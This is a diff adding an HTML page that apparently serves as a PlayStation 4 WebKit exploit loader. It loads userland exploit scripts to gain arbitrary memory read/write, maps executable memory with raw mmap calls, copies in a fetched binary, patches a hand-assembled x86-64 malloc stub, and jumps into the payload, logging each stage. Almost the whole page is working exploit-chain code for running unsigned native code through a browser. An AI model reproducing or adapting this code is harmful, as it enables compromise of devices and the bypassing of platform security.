@@ -1,0 +1,250 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-store, max-age=0">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Payload exec · 14.04</title>
+<style>
+*{box-sizing:border-box}
+html,body{margin:0;height:100%;background:#050e16;color:#d6f0fb;font:15px/1.4 Arial,sans-serif}
+body{display:flex;flex-direction:column}
+#Header{padding:.5rem;text-align:center}
+h1{margin:.4rem 0 .1rem;color:#7df3ff;font-size:1.5rem}
+#Header p{margin:.2rem 0;color:#9fd4e6;font-size:.9rem}
+#liveLog{height:1.4em;overflow:hidden;white-space:nowrap;text-overflow:ellipsis;text-align:center;color:#7df3ff;font:700 13px/1.4 monospace;padding:0 .5rem}
+#log{position:fixed;left:.5rem;right:.5rem;top:92px;bottom:.5rem;overflow-y:auto;background:rgba(3,12,20,.9);border:1px solid #0e3346;border-radius:6px;padding:10px 12px;margin:0;color:#d6f0fb;font:14px/1.4 monospace;white-space:pre-wrap;word-break:break-word}
+</style>
+</head>
+<body>
+<div id="Header">
+  <h1>Payload exec - Avatar private</h1>
+  <p>afterglow ARW with stage markers, then the smoke payload</p>
+</div>
+<div id="liveLog" role="status">Starting WebKit...</div>
+<pre id="log">Starting WebKit...</pre>
+<div id="console" hidden></div>
+<script>
+const STAGE_KEY = 'execload_stage';
+const TAIL_KEY = 'execload_tail';
+
+const logger = {
+  init() {
+    this.console = document.getElementById('console');
+    this.liveLog = document.getElementById('liveLog');
+    this.logEl = document.getElementById('log');
+    this.lines = [];
+    this.liveLog.textContent = 'Starting WebKit...';
+    this.logEl.textContent = 'Starting WebKit...';
+
+    let prev = null;
+    let tail = [];
+    try {
+      prev = localStorage.getItem(STAGE_KEY);
+      tail = JSON.parse(localStorage.getItem(TAIL_KEY) || '[]');
+      localStorage.removeItem(STAGE_KEY);
+      localStorage.setItem(TAIL_KEY, '[]');
+    } catch (e) {}
+
+    this.log('[i]', 'build 76');
+
+    if (prev && prev !== 'done') {
+      this.log('[i]', 'prev run died at stage: ' + prev);
+      for (const line of tail.slice(-12)) this.log('[i]', 'prev| ' + line);
+    } else if (prev === 'done') {
+      this.log('[i]', 'prev run completed');
+    }
+  },
+  info(msg) { this.log('[+]', msg); },
+  error(msg) { this.log('[-]', msg); },
+  debug(msg) { this.log('[*]', msg); },
+  log(prefix, msg) {
+    const message = String(msg).replace(/[^\S\n]+/g, ' ').trim();
+    const line = prefix + ' ' + message;
+    this.liveLog.textContent = line;
+    this.liveLog.title = line;
+    this.lines.push(line);
+    if (this.lines.length > 600) this.lines.splice(0, this.lines.length - 600);
+    this.logEl.textContent = this.lines.join('\n');
+    this.logEl.scrollTop = this.logEl.scrollHeight;
+    try {
+      const tail = JSON.parse(localStorage.getItem(TAIL_KEY) || '[]');
+      tail.push(line);
+      if (tail.length > 40) tail.splice(0, tail.length - 40);
+      localStorage.setItem(TAIL_KEY, JSON.stringify(tail));
+    } catch (e) {}
+  },
+};
+
+function stage(name) {
+  try { localStorage.setItem(STAGE_KEY, name); } catch (e) {}
+}
+
+window.onerror = function (message, source, line, column, error) {
+  let msg = message;
+  if (error && error.stack) msg += '\n' + error.stack;
+  else msg += '\n@' + source + ':' + line + ':' + column;
+  logger.error(msg);
+  return true;
+};
+
+window.onunhandledrejection = function (event) {
+  const err = event && event.reason;
+  let msg = err && err.message ? err.message : String(err);
+  if (err && err.stack) msg += '\n' + err.stack;
+  logger.error(msg);
+};
+
+function load_script(src) {
+  return new Promise((resolve, reject) => {
+    const script = document.createElement('script');
+    script.src = src;
+    script.onload = resolve;
+    script.onerror = () => reject(new Error('Failed to load script: ' + src));
+    document.head.appendChild(script);
+  });
+}
+
+async function fetch_bin(src) {
+  const res = await fetch(src, { cache: 'no-store' });
+  if (!res.ok) throw new Error('Failed to fetch ' + src + ' (' + res.status + ')');
+  return new Uint8Array(await res.arrayBuffer());
+}
+
+const OFF_INIT_LIBC = 0x38d;
+const OFF_MAIN = 0x8;
+const OFF_INIT_KERNEL = 0xa54;
+const OFF_LIBC_HANDLE = 0x15d8;
+const OFF_MALLOC_SLOT = 0x15e0;
+const OFF_SKLS_SLOT = 0x1850;
+const OFF_STUB = 0x2000;
+
+function build_malloc_stub(stub) {
+  stub.set([0x48, 0x8b, 0x05, 0x39, 0x00, 0x00, 0x00], 0); // mov rax,[rip+0x39]
+  stub.set([0x48, 0x8d, 0x48, 0x0f], 7);                   // lea rcx,[rax+0xf]
+  stub.set([0x48, 0x83, 0xe1, 0xf0], 11);                  // and rcx,-16
+  stub.set([0x48, 0x8d, 0x14, 0x39], 15);                  // lea rdx,[rcx+rdi]
+  stub.set([0x48, 0x83, 0xc2, 0x0f], 19);                  // add rdx,0xf
+  stub.set([0x48, 0x83, 0xe2, 0xf0], 23);                  // and rdx,-16
+  stub.set([0x48, 0x89, 0x15, 0x1e, 0x00, 0x00, 0x00], 27); // mov [rip+0x1e],rdx
+  stub.set([0x48, 0x89, 0xc8], 34);                        // mov rax,rcx
+  stub.set([0xc3], 37);                                    // ret
+}
+
+async function execute_payload(params) {
+  logger.info('===EXEC===');
+
+  stage('FETCH');
+  const bin = await fetch_bin('smoke.bin?v=shen36');
+  logger.info('smoke.bin: ' + bin.length + ' bytes');
+
+  fn.mmap = new NativeFunction(0x1dd, 'bint');
+
+  const page = 0x4000;
+  const size = (bin.length + page - 1) & ~(page - 1);
+
+  stage('MMAP-IMAGE');
+  const image = fn.mmap.invoke(0, size, 0x7, 0x1002, -1, 0);
+  logger.info('image: ' + image);
+  if (image.eq(-1)) throw new Error('Unable to mmap image !!');
+
+  stage('COPY');
+  mem.copy(image, bin.buffer.data(), bin.length);
+  logger.info('head: ' + String(arw.view(image).getBInt(0, true)));
+
+  stage('MMAP-ARENA');
+  const arena = fn.mmap.invoke(0, 0x10000, 0x7, 0x1002, -1, 0);
+  logger.info('arena: ' + arena);
+  if (arena.eq(-1)) throw new Error('Unable to mmap arena !!');
+
+  if (params.get('init') === '1') {
+    stage('INIT-KERNEL');
+    const rc = new NativeFunction(image.add(OFF_INIT_KERNEL), 'number').invoke();
+    logger.info('initKernel rc: ' + rc);
+
+    const skls = arw.view(image.add(OFF_SKLS_SLOT)).getBInt(0, true);
+    logger.info('sceKernelLoadStartModule slot: ' + String(skls));
+
+    if (!skls.eq(0)) {
+      stage('INIT-LIBC');
+      new NativeFunction(image.add(OFF_INIT_LIBC), 'number').invoke();
+      logger.info('initLibc done');
+    } else {
+      logger.info('libkernel resolve blocked, initLibc skipped');
+    }
+  }
+
+  const libc_handle = arw.view(image.add(OFF_LIBC_HANDLE)).getInt32(0, true);
+  const malloc_slot = arw.view(image.add(OFF_MALLOC_SLOT)).getBInt(0, true);
+  logger.info('libc handle: ' + libc_handle + ' malloc slot: ' + String(malloc_slot));
+
+  if (malloc_slot.eq(0)) {
+    stage('STUB');
+    const stub = new Uint8Array(0x48);
+    build_malloc_stub(stub);
+
+    const stub_addr = image.add(OFF_STUB);
+    mem.copy(stub_addr, stub.buffer.data(), stub.length);
+    arw.view(stub_addr.add(0x40)).setBInt(0, arena, true);
+    arw.view(image.add(OFF_MALLOC_SLOT)).setBInt(0, stub_addr, true);
+    logger.info('slot now: ' + String(arw.view(image.add(OFF_MALLOC_SLOT)).getBInt(0, true)));
+    logger.info('malloc stub installed at ' + stub_addr);
+  }
+
+  stage('MAIN');
+  logger.info('calling payload at ' + image.add(OFF_MAIN));
+
+  const ret = new NativeFunction(image.add(OFF_MAIN), 'number').invoke();
+
+  logger.info('payload returned: ' + ret);
+  logger.info(ret === 0 ? 'SMOKE PASS' : 'SMOKE FAIL');
+  stage('done');
+  logger.info('===DONE=== payload executed');
+}
+
+async function main() {
+  logger.init();
+
+  const params = new URLSearchParams(location.search);
+
+  // afterglow's default carrier is ~96 MB and OOMs this WebProcess; the
+  // light core is URL-param driven, so force it instead of trusting the URL
+  if (params.get('hx1400') !== '1') {
+    params.set('hx1400', '1');
+    location.replace(location.pathname + '?' + params.toString());
+    return;
+  }
+
+  stage('LOAD-MISC');
+  await load_script('src/misc.js?v=shen36');
+
+  version.init();
+
+  if (version.console !== 4) {
+    throw new Error('PS4 only host. Detected PlayStation ' + version.console);
+  }
+
+  stage('LOAD-IMPL');
+  await load_script('src/ps4/impl.js?v=shen36');
+
+  stage('LOAD-USERLAND');
+  await load_script('src/userland.js?v=shen36');
+
+  stage('USERLAND-MAIN');
+  await userland_main();
+  stage('ARW-OK');
+
+  if (params.get('stage') === 'arw') {
+    logger.info('stopped after ARW (param)');
+    stage('done');
+    return;
+  }
+
+  logger.info('ARW is live, running smoke payload...');
+  await execute_payload(params);
+}
+
+main();
+</script>
+</body>
+</html>
